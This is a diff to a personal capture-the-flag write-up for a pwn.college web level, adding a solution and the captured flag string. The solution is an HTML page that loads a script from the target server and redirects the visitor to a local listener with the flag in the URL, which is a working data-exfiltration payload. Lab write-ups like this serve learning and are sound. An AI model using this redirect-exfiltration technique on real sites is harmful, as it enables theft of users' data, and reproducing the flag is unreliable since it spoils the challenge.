@@ -588,7 +588,29 @@ i ran the command `/challenge/server` and `/challenge/client` and i got the flag
 
 ## Including JavaScript
 
-### The flag is
+In this level we need a access the `flag` from `/challenge/server` \
+For that we need to first retrieve it to our website and ex filtrate it \
+For that i have used the code 
+
+```
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Document</title>
+</head>
+<body>
+    <script src="http://challenge.localhost/submit"></script>
+    <script>window.location = "http://localhost:1337/?flag=" + flag;</script>
+</body>
+</html>
+```
+and i saved this code in the path `~/public_html/solve.html` and ran the command\
+`python3 -m http.server 1337` this will start serving the website and after that\
+in another terminal i started /challenge/client and i got the flag \
+
+### The flag is pwn.college{YU-F7kcKTdAGYxz2CwKkA6pYO0J.0lNxATNxwCMwQjN0IzW}
 
 ## HTTP (Javascript)
 
